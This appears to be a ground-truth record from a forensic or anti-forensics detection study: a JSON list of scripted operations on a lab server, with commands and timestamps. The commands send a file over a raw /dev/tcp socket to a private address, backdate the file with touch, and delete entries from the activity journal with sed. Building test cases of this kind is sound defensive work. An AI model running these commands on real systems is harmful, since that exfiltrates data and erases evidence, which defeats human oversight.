@@ -1,0 +1,86 @@
+[
+  {
+    "operation": "create",
+    "object": "/home/user/bos41-study/S3/payload.txt",
+    "command": "printf 'case-three-payload\\n' > /home/user/bos41-study/S3/payload.txt && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl create /home/user/bos41-study/S3/payload.txt",
+    "concealment": false,
+    "host": "server",
+    "guest_start": "2026-11-29T18:45:29.264941406+00:00",
+    "host_start": "2026-11-29T18:45:31.784304+00:00",
+    "guest_end": "2026-11-29T18:45:29.799055695+00:00",
+    "host_end": "2026-11-29T18:45:32.317536+00:00",
+    "verified_execution": "exit_zero_and_private_controller_checks"
+  },
+  {
+    "operation": "rename",
+    "object": "/home/user/bos41-study/S3/renamed.txt",
+    "command": "mv /home/user/bos41-study/S3/payload.txt /home/user/bos41-study/S3/renamed.txt && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl rename /home/user/bos41-study/S3/renamed.txt",
+    "concealment": false,
+    "host": "server",
+    "guest_start": "2026-11-29T18:45:30.852041300+00:00",
+    "host_start": "2026-11-29T18:45:33.372404+00:00",
+    "guest_end": "2026-11-29T18:45:31.386789857+00:00",
+    "host_end": "2026-11-29T18:45:33.910030+00:00",
+    "verified_execution": "exit_zero_and_private_controller_checks"
+  },
+  {
+    "operation": "connect",
+    "object": "192.168.41.20:18453",
+    "command": "exec 9<>/dev/tcp/192.168.41.20/18453 && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl connect 192.168.41.20:18453",
+    "concealment": false,
+    "host": "server",
+    "guest_start": "2026-11-29T18:45:32.440231960+00:00",
+    "host_start": "2026-11-29T18:45:34.963315+00:00",
+    "guest_end": "2026-11-29T18:45:32.981901389+00:00",
+    "host_end": "2026-11-29T18:45:35.503160+00:00",
+    "verified_execution": "exit_zero_and_private_controller_checks"
+  },
+  {
+    "operation": "send",
+    "object": "/home/user/bos41-study/S3/renamed.txt",
+    "command": "cat /home/user/bos41-study/S3/renamed.txt >&9 && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl send /home/user/bos41-study/S3/renamed.txt",
+    "concealment": false,
+    "host": "server",
+    "guest_start": "2026-11-29T18:45:34.039193372+00:00",
+    "host_start": "2026-11-29T18:45:36.558879+00:00",
+    "guest_end": "2026-11-29T18:45:34.532673236+00:00",
+    "host_end": "2026-11-29T18:45:37.053868+00:00",
+    "verified_execution": "exit_zero_and_private_controller_checks"
+  },
+  {
+    "operation": "close_connection",
+    "object": "192.168.41.20:18453",
+    "command": "exec 9>&- && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl close_connection 192.168.41.20:18453",
+    "concealment": false,
+    "host": "server",
+    "guest_start": "2026-11-29T18:45:35.586520966+00:00",
+    "host_start": "2026-11-29T18:45:38.108413+00:00",
+    "guest_end": "2026-11-29T18:45:36.076243858+00:00",
+    "host_end": "2026-11-29T18:45:38.599279+00:00",
+    "verified_execution": "exit_zero_and_private_controller_checks"
+  },
+  {
+    "operation": "backdate",
+    "object": "/home/user/bos41-study/S3/renamed.txt",
+    "command": "touch -d 2020-01-02T03:04:05Z /home/user/bos41-study/S3/renamed.txt",
+    "concealment": true,
+    "host": "server",
+    "guest_start": "2026-11-29T18:45:37.134755693+00:00",
+    "host_start": "2026-11-29T18:45:39.654346+00:00",
+    "guest_end": "2026-11-29T18:45:37.605941930+00:00",
+    "host_end": "2026-11-29T18:45:40.129211+00:00",
+    "verified_execution": "exit_zero_and_private_controller_checks"
+  },
+  {
+    "operation": "redact_log",
+    "object": "/home/user/bos41-study/S3/case-journal.jsonl",
+    "command": "sed -i '/\"operation\": \"rename\"/d; /\"operation\": \"send\"/d' /home/user/bos41-study/S3/case-journal.jsonl",
+    "concealment": true,
+    "host": "server",
+    "guest_start": "2026-11-29T18:45:38.661093708+00:00",
+    "host_start": "2026-11-29T18:45:41.182889+00:00",
+    "guest_end": "2026-11-29T18:45:39.139150709+00:00",
+    "host_end": "2026-11-29T18:45:41.659506+00:00",
+    "verified_execution": "exit_zero_and_private_controller_checks"
+  }
+]
